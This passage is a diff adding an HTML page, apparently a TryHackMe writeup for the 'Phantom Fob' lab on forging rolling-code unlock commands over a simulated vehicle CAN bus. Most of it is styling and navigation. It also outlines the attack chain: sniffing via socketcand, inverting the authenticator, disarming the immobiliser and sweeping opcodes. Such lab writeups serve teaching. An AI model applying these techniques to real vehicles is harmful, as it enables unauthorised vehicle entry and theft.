@@ -1,0 +1,1223 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Phantom Fob — TryHackMe Writeup | Remote Coders</title>
+<meta name="description" content="The fob locks but won’t unlock. Codes change every second, forge the signal; don’t replay it. Full TryHackMe Phantom Fob CAN bus rolling-code forgery walkthrough.">
+<meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
+<meta property="og:title" content="Phantom Fob — TryHackMe Writeup">
+<meta property="og:description" content="Sniff a simulated vehicle CAN bus over socketcand, invert the fob's rolling authenticator, and forge the hidden Unlock command.">
+<meta property="og:image" content="https://cdn-images.tryhackme.com/room-icons/685a887c7a55e244ac4eb469-1789472554178">
+<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/685a887c7a55e244ac4eb469-1789472570064">
+<script>
+(function(){ try{ var t=localStorage.getItem('rc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
+</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:ital,wdth,wght@0,62..125,100..900&family=Geist+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#f2f1ee; --bg-raised:#faf9f7; --bg-sunken:#e9e8e4;
+  --ink:#101014; --ink-strong:#000; --muted:#1010149e; --faint:#1010146b;
+  --line:#10101429; --line-strong:#10101466;
+  --accent:#2d81ff; --accent-ink:#1659c4;
+  --invert-bg:#101014; --invert-fg:#f2f1ee;
+  --app:#ff4d6d; --app-ink:#d61f3c;
+  --font-display:"Archivo",system-ui,sans-serif;
+  --font-body:"Inter",system-ui,sans-serif;
+  --font-mono:"Geist Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
+  color-scheme:light;
+}
+:root[data-theme="dark"]{
+  --bg:#0b0b0c; --bg-raised:#111214; --bg-sunken:#060607;
+  --ink:#f2f1ee; --ink-strong:#fff; --muted:#f2f1ee99; --faint:#f2f1ee61;
+  --line:#f2f1ee26; --line-strong:#f2f1ee66;
+  --accent:#2d81ff; --accent-ink:#74aaff;
+  --invert-bg:#fff; --invert-fg:#0b0b0c;
+  --app:#ff4d6d; --app-ink:#ff7587;
+  color-scheme:dark;
+}
+@media (prefers-color-scheme:dark){
+  :root:not([data-theme="light"]){
+    --bg:#0b0b0c; --bg-raised:#111214; --bg-sunken:#060607;
+    --ink:#f2f1ee; --ink-strong:#fff; --muted:#f2f1ee99; --faint:#f2f1ee61;
+    --line:#f2f1ee26; --line-strong:#f2f1ee66;
+    --accent:#2d81ff; --accent-ink:#74aaff;
+    --invert-bg:#fff; --invert-fg:#0b0b0c;
+    --app:#ff4d6d; --app-ink:#ff7587;
+    color-scheme:dark;
+  }
+}
+
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth;scroll-padding-top:112px;overflow-x:clip}
+body{background:var(--bg);color:var(--ink);font:400 16px/1.5 var(--font-body);-webkit-font-smoothing:antialiased;overflow-x:clip}
+img,svg{display:block}a{color:inherit}
+::selection{background:var(--accent);color:#fff}
+:focus-visible{outline:2px solid var(--accent);outline-offset:3px}
+
+.hud{font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase}
+.faint{color:var(--faint)}.muted{color:var(--muted)}.app-hl{color:var(--app-ink)}
+.skip{position:absolute;left:16px;top:-48px;z-index:100;background:var(--invert-bg);color:var(--invert-fg);padding:10px 16px;font-family:var(--font-mono);font-size:12px;transition:top .2s}
+.skip:focus{top:12px}
+[data-reveal]{opacity:0;transform:translateY(14px);transition:opacity .65s cubic-bezier(.2,0,.2,1),transform .65s cubic-bezier(.2,0,.2,1)}
+[data-reveal].in{opacity:1;transform:none}
+@media (prefers-reduced-motion:reduce){[data-reveal]{opacity:1;transform:none;transition:none}html{scroll-behavior:auto}}
+
+/* Sticky Top Nav */
+.hdr{position:sticky;top:0;z-index:50;width:100%;border-bottom:1px solid var(--line);background:color-mix(in srgb,var(--bg) 95%,transparent);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px)}
+.hdr-in{display:flex;min-height:48px;align-items:stretch;justify-content:space-between}
+.hdr-left{display:flex;min-width:0;align-items:stretch}
+.brand-cell{display:flex;align-items:center;gap:10px;border-right:1px solid var(--line);padding:0 16px;text-decoration:none;color:var(--ink-strong)}
+.brand-cell:hover{opacity:.75}@media(min-width:640px){.brand-cell{padding:0 20px}}
+.brand-cell img{width:24px;height:24px;border-radius:6px;object-fit:cover}
+.mainnav{display:none;align-items:stretch}@media(min-width:1024px){.mainnav{display:flex}}
+.mainnav ul{display:flex;height:100%;align-items:stretch;list-style:none}
+.mainnav li{display:flex;align-items:stretch}
+.mainnav li.sep{margin-left:6px;border-left:1px solid var(--line);padding-left:6px}
+.navlink{display:flex;height:100%;align-items:center;padding:0 10px;font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase;white-space:nowrap;color:var(--muted);text-decoration:none}
+.navlink>span{display:flex;align-items:center;gap:6px;padding:2px 6px}
+.navlink:hover{color:var(--ink)}.navlink:hover>span,.navlink.active>span{background:var(--invert-bg);color:var(--invert-fg)}
+.hdr-right{display:flex;flex:none;align-items:stretch}
+.right-cluster{display:none;align-items:stretch}@media(min-width:768px){.right-cluster{display:flex}}
+.iconcell{display:flex;width:48px;align-items:center;justify-content:center;border:0;border-left:1px solid var(--line);color:var(--muted);background:none;cursor:pointer;text-decoration:none;transition:background-color .12s,color .12s}
+.iconcell:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.iconcell svg{width:16px;height:16px}
+.cell-mobile{display:flex}@media(min-width:768px){.cell-mobile{display:none}}
+.cell-burger{display:flex}@media(min-width:1024px){.cell-burger{display:none}}
+.cell-burger.open{background:var(--invert-bg);color:var(--invert-fg)}
+.hdr-cta{height:100%;padding:8px 20px;border:0;border-left:1px solid var(--line)}
+
+/* Buttons */
+.btn{display:inline-flex;width:fit-content;align-items:center;justify-content:center;gap:8px;border-radius:0;font-family:var(--font-mono);font-size:11px;font-weight:700;line-height:1;letter-spacing:.12em;text-transform:uppercase;white-space:nowrap;text-decoration:none;cursor:pointer;transition:opacity .15s,background-color .15s,color .15s,border-color .15s}
+.btn svg{width:16px;height:16px;flex:none}
+.btn-primary{height:48px;padding:0 24px;border:1px solid transparent;background:var(--invert-bg);color:var(--invert-fg)}
+.btn-primary:hover{opacity:.82}
+.btn-outline{height:48px;padding:0 24px;border:1px solid var(--line-strong);background:var(--bg);color:var(--ink)}
+.btn-outline:hover{background:var(--invert-bg);color:var(--invert-fg);border-color:transparent}
+
+/* Mobile drawer */
+.mmenu{position:fixed;left:0;right:0;top:49px;bottom:0;z-index:45;background:var(--bg);display:none;flex-direction:column;overflow-y:auto}
+.mmenu.open{display:flex}
+.mmenu nav{padding:10px 0}
+.mmenu a.mlink{display:block;padding:15px 16px;font-family:var(--font-mono);font-size:11px;font-weight:500;letter-spacing:.15em;text-transform:uppercase;color:var(--ink);text-decoration:none}
+.mmenu a.mlink .chip{display:inline-block;background:var(--invert-bg);color:var(--invert-fg);padding:3px 7px}
+.mmenu-spacer{flex:1}
+.mmenu-cta{display:flex;height:48px;align-items:center;justify-content:center;background:var(--invert-bg);color:var(--invert-fg);font-family:var(--font-mono);font-size:11px;font-weight:700;letter-spacing:.15em;text-transform:uppercase;text-decoration:none}
+
+/* Frame, ticks, sticky eyebrows */
+section{position:relative}
+.section-rule{position:absolute;left:0;right:0;top:0;height:1px;background:var(--line)}
+.frame{position:relative;margin:0 auto;max-width:1280px;border-left:1px solid var(--line);border-right:1px solid var(--line)}
+.tick{pointer-events:none;width:11px;height:11px;position:absolute;z-index:31}
+.tick::before,.tick::after{content:"";background:var(--line-strong);position:absolute}
+.tick::before{width:1px;top:5px;bottom:0;left:5px}
+.tick::after{height:1px;top:5px;left:0;right:0}
+.tick-l{top:-5px;left:-6px}.tick-r{top:-5px;right:-5px}
+.tick-in-tl{top:8px;left:8px;opacity:.6}.tick-in-tr{top:8px;right:8px;opacity:.6}
+.tick-in-bl{bottom:8px;left:8px;opacity:.6}.tick-in-br{bottom:8px;right:8px;opacity:.6}
+
+.eyebrow{position:sticky;top:48px;z-index:30;border-top:1px solid var(--line);border-bottom:1px solid var(--line);background:color-mix(in srgb,var(--bg) 60%,transparent);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px)}
+.eyebrow-in{display:flex;align-items:center;justify-content:space-between;gap:16px;padding:12px 24px}@media(min-width:768px){.eyebrow-in{padding:12px 40px}}
+.eyebrow .rhs{display:none}@media(min-width:640px){.eyebrow .rhs{display:block}}
+
+/* Centered Hero */
+.hero-center{position:relative;overflow:hidden;display:flex;flex-direction:column;align-items:center;text-align:center;padding:56px 24px}@media(min-width:768px){.hero-center{padding:80px 40px}}
+.hero-center>*:not(.hero-banner){position:relative;z-index:1}
+.hero-banner{position:absolute;inset:0;z-index:0;pointer-events:none;overflow:hidden}
+.hero-banner img{width:100%;height:100%;object-fit:cover;object-position:center 28%;opacity:.32;filter:saturate(1.08) contrast(1.04);transform:scale(1.02)}
+:root[data-theme="dark"] .hero-banner img{opacity:.42}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) .hero-banner img{opacity:.42}}
+.hero-banner::after{content:"";position:absolute;inset:0;background:radial-gradient(ellipse 68% 52% at 50% 24%,color-mix(in srgb,var(--bg) 18%,transparent) 0%,color-mix(in srgb,var(--bg) 68%,transparent) 62%,var(--bg) 100%),linear-gradient(to bottom,color-mix(in srgb,var(--bg) 32%,transparent) 0%,color-mix(in srgb,var(--bg) 72%,transparent) 52%,var(--bg) 96%)}
+.app-badge{display:flex;flex-direction:column;align-items:center;gap:20px;margin-bottom:24px}
+.app-icon{width:96px;height:96px;border-radius:0;object-fit:contain;filter:drop-shadow(0 12px 28px rgba(0,0,0,.38)) drop-shadow(0 0 24px color-mix(in srgb,var(--app) 28%,transparent));border:0}@media(min-width:768px){.app-icon{width:112px;height:112px}}
+.app-name-row{display:flex;align-items:center;gap:12px}
+.num-pill{font-family:var(--font-mono);font-size:11px;font-weight:700;letter-spacing:.15em;background:var(--app);color:#000;padding:4px 8px}
+.app-wordmark{font-family:var(--font-display);font-weight:500;font-size:24px;letter-spacing:-.03em;color:var(--ink-strong)}
+.app-wordmark span{color:var(--app-ink)}
+
+.hero-center h1{max-width:896px;font-family:var(--font-display);font-weight:500;font-size:38px;line-height:1.02;letter-spacing:-.035em;color:var(--ink-strong)}
+@media(min-width:640px){.hero-center h1{font-size:48px}}
+@media(min-width:768px){.hero-center h1{font-size:60px}}
+@media(min-width:1024px){.hero-center h1{font-size:72px}}
+.hero-sub{margin-top:24px;max-width:576px;font-size:18px;line-height:1.65;color:var(--muted)}
+
+.hero-actions{margin-top:32px;display:flex;flex-direction:column;align-items:center;gap:20px;width:100%}
+.btnrow{display:flex;flex-wrap:wrap;justify-content:center;gap:12px;width:100%}
+@media(max-width:639px){.btnrow .btn{width:100%}}
+
+.share{display:grid;grid-template-columns:1fr 1fr;gap:1px;border:1px solid var(--line);background:var(--line)}
+@media(min-width:640px){.share{display:flex;width:fit-content}}
+.share-label{display:flex;height:36px;align-items:center;justify-content:center;background:var(--bg);padding:0 12px;color:var(--faint)}
+.btn-share{height:36px;padding:8px 12px;border:0;background:var(--bg);color:var(--muted)}
+.btn-share:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.btn-share svg{width:14px;height:14px}
+
+/* Hero Showcase Figure */
+.showcase{border-top:1px solid var(--line)}
+.showcase-bar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:8px 24px}@media(min-width:768px){.showcase-bar{padding:8px 40px}}
+.showcase-stage{position:relative;background:var(--bg-sunken);padding:28px 24px}@media(min-width:768px){.showcase-stage{padding:48px 40px}}
+.pipeline-box{max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px}@media(min-width:768px){.pipeline-box{padding:36px}}
+.pipeline-grid{display:grid;gap:1px;background:var(--line);border:1px solid var(--line);margin-top:20px}
+@media(min-width:768px){.pipeline-grid{grid-template-columns:repeat(4,1fr)}}
+.pcell{background:var(--bg);padding:18px}
+.pcell .v{margin-top:8px;font-family:var(--font-display);font-weight:600;font-size:24px;letter-spacing:-.02em;color:var(--ink-strong)}
+.pcell p{margin-top:6px;font-size:13px;color:var(--muted);line-height:1.5}
+
+/* Section headers & grids */
+.sec-head{padding:56px 24px}@media(min-width:768px){.sec-head{padding:80px 40px}}
+.sec-head h2{max-width:768px;font-family:var(--font-display);font-weight:500;font-size:38px;line-height:1.02;letter-spacing:-.035em;color:var(--ink-strong)}
+@media(min-width:640px){.sec-head h2{font-size:48px}}
+@media(min-width:768px){.sec-head h2{font-size:60px}}
+.grid-3{display:grid;gap:1px;border-top:1px solid var(--line);background:var(--line);list-style:none}
+@media(min-width:768px){.grid-3{grid-template-columns:repeat(3,1fr)}}
+.gcard{background:var(--bg);padding:24px}@media(min-width:768px){.gcard{padding:32px}}
+.gcard-top{display:flex;align-items:center;justify-content:space-between;gap:16px}
+.gcard h3{margin-top:24px;font-family:var(--font-display);font-weight:500;font-size:24px;letter-spacing:-.02em;color:var(--ink-strong)}
+.gcard p{margin-top:8px;color:var(--muted);line-height:1.65;font-size:15px}
+
+/* Walkthrough cards */
+.walk-grid{display:grid;gap:1px;background:var(--line);border-top:1px solid var(--line)}
+@media(min-width:1024px){.walk-grid{grid-template-columns:repeat(2,1fr)}}
+.wcard{background:var(--bg);padding:28px 24px;min-width:0}@media(min-width:768px){.wcard{padding:36px 40px}}
+.wcard.full{grid-column:1 / -1}
+.wcard-head{display:flex;align-items:center;justify-content:space-between;gap:16px;margin-bottom:16px}
+.wcard h3{font-family:var(--font-display);font-weight:500;font-size:26px;letter-spacing:-.025em;color:var(--ink-strong);margin-bottom:10px}
+.wcard p{color:var(--muted);line-height:1.7;font-size:15px}
+.wcard p+p{margin-top:10px}
+.wcard strong{color:var(--ink)}
+.wcard ul,.wcard ol{margin:12px 0 0 20px;color:var(--muted);display:flex;flex-direction:column;gap:7px;font-size:15px;line-height:1.6}
+.wcard hr{border:0;border-top:1px solid var(--line);margin:24px 0}
+.wcard pre{margin-top:14px;padding:14px 16px;border:1px solid var(--line);background:var(--bg-sunken);font-family:var(--font-mono);font-size:12.5px;line-height:1.65;color:var(--ink);overflow-x:auto}
+.wcard code,td code{font-family:var(--font-mono);font-size:.88em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+.wcard pre code{border:0;background:transparent;padding:0}
+.wcard blockquote{margin:14px 0 0;padding:14px 18px;border:1px solid var(--line);border-left:3px solid var(--app);background:var(--bg-sunken);color:var(--ink);font-size:15px;line-height:1.65}
+.inline-code{font-family:var(--font-mono);font-size:.88em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+
+/* Code blocks */
+.codeblock{border-top:1px solid var(--line);background:var(--bg-sunken)}
+.codebar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:10px 24px}@media(min-width:768px){.codebar{padding:10px 40px}}
+.copy-btn{border:1px solid var(--line);background:var(--bg);color:var(--muted);font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;padding:7px 10px;cursor:pointer;white-space:nowrap}
+.copy-btn:hover{background:var(--invert-bg);color:var(--invert-fg)}
+.codeblock pre{overflow-x:auto;padding:24px;font-family:var(--font-mono);font-size:13px;line-height:1.75;color:var(--ink)}@media(min-width:768px){.codeblock pre{padding:24px 40px}}
+.prompt{color:var(--app-ink);user-select:none}
+pre .cmt{color:var(--faint)}
+pre .ok{color:var(--app-ink);font-weight:700}
+.code-actions{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.code-link{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;padding:7px 10px;border:1px solid var(--line);text-decoration:none;color:var(--muted);background:var(--bg)}
+.code-link:hover{background:var(--invert-bg);color:var(--invert-fg)}
+
+/* Tables */
+.table-wrap{border-top:1px solid var(--line);overflow-x:auto;background:var(--bg)}
+table{width:100%;border-collapse:collapse;font-size:14px}
+th,td{padding:14px 24px;text-align:left;border-bottom:1px solid var(--line);vertical-align:top}@media(min-width:768px){th,td{padding:14px 40px}}
+th{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:var(--faint);background:var(--bg-sunken)}
+td{color:var(--muted)}td strong{color:var(--ink)}
+tr:last-child td{border-bottom:0}
+.tag-cell{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;padding:3px 7px;border:1px solid var(--line);display:inline-block}
+.tag-cell.ok{color:var(--app-ink);border-color:color-mix(in srgb,var(--app) 45%,transparent);background:color-mix(in srgb,var(--app) 10%,transparent)}
+.tag-cell.warn{color:var(--accent-ink);border-color:color-mix(in srgb,var(--accent) 45%,transparent);background:color-mix(in srgb,var(--accent) 10%,transparent)}
+
+/* Split CTA + answers grid */
+.split-cta{display:grid;gap:1px;background:var(--line)}
+@media(min-width:1024px){.split-cta{grid-template-columns:minmax(0,7fr) minmax(0,4fr)}}
+.split-panel{background:var(--bg);padding:24px;display:flex;flex-direction:column}@media(min-width:768px){.split-panel{padding:40px}}
+.split-panel h3{margin-top:20px;font-family:var(--font-display);font-weight:500;font-size:30px;line-height:1.05;letter-spacing:-.03em;color:var(--ink-strong)}@media(min-width:640px){.split-panel h3{font-size:36px}}
+.split-panel p{margin-top:16px;max-width:560px;line-height:1.65;color:var(--muted)}
+.check-row{margin-top:24px;display:flex;flex-wrap:wrap;gap:10px 24px;list-style:none}
+.check-row li{display:flex;align-items:center;gap:6px;color:var(--muted)}
+.check-row svg{width:14px;height:14px;color:var(--app-ink)}
+
+.flag-box{background:var(--invert-bg);color:var(--invert-fg);padding:24px;display:flex;flex-direction:column;justify-content:center}@media(min-width:768px){.flag-box{padding:40px}}
+.flag-box .hud{color:color-mix(in srgb,var(--invert-fg) 58%,transparent)}
+.flag-val{margin-top:14px;font-family:var(--font-mono);font-size:clamp(16px,2.2vw,24px);font-weight:700;line-height:1.35;word-break:break-all}
+.flag-box .btn{margin-top:22px;width:100%;height:48px;background:var(--app);color:#000;border:0}
+.flag-box .btn:hover{opacity:.85}
+
+.answers-grid{display:grid;gap:1px;background:var(--line);border-top:1px solid var(--line)}
+@media(min-width:768px){.answers-grid{grid-template-columns:repeat(2,1fr)}}
+@media(min-width:1280px){.answers-grid{grid-template-columns:repeat(3,1fr)}}
+.acard{background:var(--bg);padding:24px;display:flex;flex-direction:column;justify-content:space-between;gap:16px}
+.acard-q{font-size:15px;color:var(--muted);line-height:1.55;margin-top:10px}
+.acard-a{display:flex;align-items:center;justify-content:space-between;gap:12px;border-top:1px solid var(--line);padding-top:14px}
+.acard-val{font-family:var(--font-mono);font-size:14px;font-weight:700;color:var(--app-ink);word-break:break-word}
+
+/* Phantom Fob extras: byte map, formulas, callouts */
+.byte-grid{display:grid;grid-template-columns:repeat(8,minmax(0,1fr));gap:4px;margin:16px 0 10px;font-family:var(--font-mono);text-align:center}
+.byte-cell{border:1px solid var(--line);background:var(--bg-sunken);padding:8px 3px;min-width:0}
+.byte-cell .bi{display:block;color:var(--faint);font-size:10px;letter-spacing:.08em}
+.byte-cell .bv{display:block;font-weight:700;font-size:13px;margin:4px 0;color:var(--ink-strong)}
+.byte-cell .br{display:block;font-size:9px;letter-spacing:.06em;text-transform:uppercase;color:var(--muted)}
+.byte-cell.hot{border-color:var(--app);background:color-mix(in srgb,var(--app) 10%,var(--bg))}
+.byte-cell.hot .br{color:var(--app-ink);font-weight:700}
+.byte-cell.seed{border-color:var(--accent);background:color-mix(in srgb,var(--accent) 8%,var(--bg))}
+@media(max-width:640px){.byte-grid{grid-template-columns:repeat(4,minmax(0,1fr))}}
+.formula{font-family:var(--font-mono);font-size:clamp(12.5px,1.5vw,15.5px);font-weight:700;padding:14px 16px;border:1px solid var(--line);border-left:3px solid var(--app);background:var(--bg-sunken);color:var(--ink-strong);margin:14px 0;overflow-x:auto}
+.callout{margin-top:16px;border:1px solid var(--line);border-left:2px solid var(--app);background:color-mix(in srgb,var(--app) 7%,var(--bg));padding:18px}
+.callout .hud{color:var(--app-ink)}
+.callout p{margin-top:8px;font-size:15px}
+.wcard .table-wrap{border:1px solid var(--line);margin-top:14px}
+.wcard th,.wcard td{padding:10px 14px}
+
+/* Footer */
+footer{border-top:1px solid var(--line)}
+.fbottom{display:flex;flex-direction:column;gap:8px;padding:20px 24px}@media(min-width:768px){.fbottom{flex-direction:row;align-items:center;justify-content:space-between;padding:20px 40px}}
+</style>
+</head>
+<body>
+<a class="skip" href="#main">Skip to writeup</a>
+
+<header class="hdr">
+  <div class="hdr-in">
+    <div class="hdr-left">
+      <a class="brand-cell" href="#top" aria-label="Phantom Fob writeup">
+        <img src="https://cdn-images.tryhackme.com/room-icons/685a887c7a55e244ac4eb469-1789472570064" alt="TryHackMe Phantom Fob room icon">
+        <span class="hud">THM · Phantom Fob</span>
+      </a>
+      <nav class="mainnav" aria-label="Main">
+        <ul>
+          <li><a class="navlink" href="#top"><span>Overview</span></a></li>
+          <li><a class="navlink" href="#concepts"><span>Concepts</span></a></li>
+          <li><a class="navlink" href="#walkthrough"><span>Walkthrough</span></a></li>
+          <li><a class="navlink" href="#commands"><span>Commands</span></a></li>
+          <li class="sep"><a class="navlink active" href="#answers"><span>Flag &amp; Answers</span></a></li>
+        </ul>
+      </nav>
+    </div>
+    <div class="hdr-right">
+      <div class="right-cluster">
+        <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/phantomfob" target="_blank" rel="noopener">Launch Room</a>
+      </div>
+      <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
+      <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="mmenu" id="mmenu" hidden>
+  <nav aria-label="Mobile">
+    <a class="mlink" href="#top">Overview</a>
+    <a class="mlink" href="#concepts">Concepts</a>
+    <a class="mlink" href="#walkthrough">Walkthrough</a>
+    <a class="mlink" href="#commands">Commands</a>
+    <a class="mlink" href="tryhackme.html">All THM Writeups</a>
+    <a class="mlink" href="#answers"><span class="chip">Flag &amp; Answers</span></a>
+  </nav>
+  <div class="mmenu-spacer"></div>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/phantomfob" target="_blank" rel="noopener">Launch TryHackMe Room</a>
+</div>
+
+<main id="main">
+  <!-- 01 HERO -->
+  <section id="top">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Automotive · CAN Bus Security</p>
+          <p class="hud faint rhs">TryHackMe · Phantom Fob Writeup</p>
+        </div>
+      </div>
+
+      <div class="hero-center">
+        <div class="hero-banner" aria-hidden="true">
+          <img src="https://cdn-images.tryhackme.com/room-icons/685a887c7a55e244ac4eb469-1789472554178" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
+        </div>
+        <div class="app-badge" data-reveal>
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/685a887c7a55e244ac4eb469-1789472570064" alt="TryHackMe Phantom Fob Room Icon" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <div class="app-name-row">
+            <span class="num-pill">CAN</span>
+            <span class="app-wordmark">Phantom <span>Fob</span></span>
+          </div>
+        </div>
+
+        <h1 data-reveal>Phantom <span class="app-hl">Fob</span>.</h1>
+        <p class="hero-sub" data-reveal>
+          The fob locks but won’t unlock. Codes change every second, forge the signal; don’t replay it.
+        </p>
+
+        <div class="hero-actions" data-reveal>
+          <div class="btnrow">
+            <a class="btn btn-primary" href="#walkthrough">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
+              Read Walkthrough
+            </a>
+            <button class="btn btn-outline copy-flag" type="button">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+              <span>Copy Flag</span>
+            </button>
+            <a class="btn btn-outline" href="https://tryhackme.com/room/phantomfob" target="_blank" rel="noopener">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
+              TryHackMe Room
+            </a>
+          </div>
+          <p class="hud faint">Task 1 · Medium · SocketCAN / socketcand · Rolling-Code Forgery · CAN Injection · Flag Captured</p>
+          <div class="share">
+            <span class="hud share-label">Share</span>
+            <button class="btn btn-share" id="copyRoomBtn" type="button">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+              <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
+            </button>
+            <a class="btn btn-share" href="https://tryhackme.com/room/phantomfob" target="_blank" rel="noopener">THM</a>
+          </div>
+        </div>
+      </div>
+
+      <figure class="showcase">
+        <div class="showcase-bar">
+          <figcaption class="hud faint">10.49.169.148 · Rolling-Code Forge Pipeline</figcaption>
+          <p class="hud faint">Phantom Fob · Task 1</p>
+        </div>
+        <div class="showcase-stage">
+          <span aria-hidden="true" class="tick tick-in-tl"></span>
+          <span aria-hidden="true" class="tick tick-in-tr"></span>
+          <span aria-hidden="true" class="tick tick-in-bl"></span>
+          <span aria-hidden="true" class="tick tick-in-br"></span>
+          <div class="pipeline-box">
+            <p class="hud app-hl">Attack Chain · Replay Is Dead, Forgery Wins</p>
+            <div class="pipeline-grid">
+              <div class="pcell">
+                <p class="hud faint">01 · Sniff</p>
+                <p class="v">Bridge</p>
+                <p>Attach to <span class="inline-code">vcan0</span> over TCP <span class="inline-code">:29536</span> and isolate the fob from decoy ECUs.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">02 · Reverse</p>
+                <p class="v">Invert</p>
+                <p>Map counter, opcode and authenticator, then solve the per-second secret from one frame.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">03 · Forge</p>
+                <p class="v">Sweep</p>
+                <p>Disarm the immobiliser, recompute fresh auth bytes, and sweep all 256 opcodes.</p>
+              </div>
+              <div class="pcell">
+                <p class="hud faint">04 · Flag</p>
+                <p class="v">Unlock</p>
+                <p>Doors pop at <span class="inline-code">0x29</span>; the flag is published to <span class="inline-code">/events</span>.</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </figure>
+    </div>
+  </section>
+
+  <!-- 02 CONCEPTS -->
+  <section id="concepts">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
+          <p class="hud faint rhs">CAN Bus · Rolling Codes · CAN Injection</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>What's <span class="app-hl">inside</span>.</h2>
+      </div>
+
+      <ol class="grid-3">
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
+          <h3>CAN Bus</h3>
+          <p>One shared broadcast wire. Doors, dashboard, engine and immobiliser ECUs all hear every frame, filtered only by arbitration ID.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
+          <h3>The Phantom Fob</h3>
+          <p>Four buttons — <span class="inline-code">Lock</span>, <span class="inline-code">Horn</span>, <span class="inline-code">Immobiliser Arm</span>, <span class="inline-code">Disarm</span> — and deliberately no Unlock.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
+          <h3>socketcand</h3>
+          <p>A daemon that bridges Linux SocketCAN over plain TCP. The lab exposes <span class="inline-code">vcan0</span> on <span class="inline-code">29536/tcp</span>.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
+          <h3>Instrument Cluster API</h3>
+          <p>Flask on <span class="inline-code">8080/tcp</span>: <span class="inline-code">/press</span> triggers buttons, <span class="inline-code">/events</span> streams cooked vehicle state over SSE.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
+          <h3>Rolling Codes</h3>
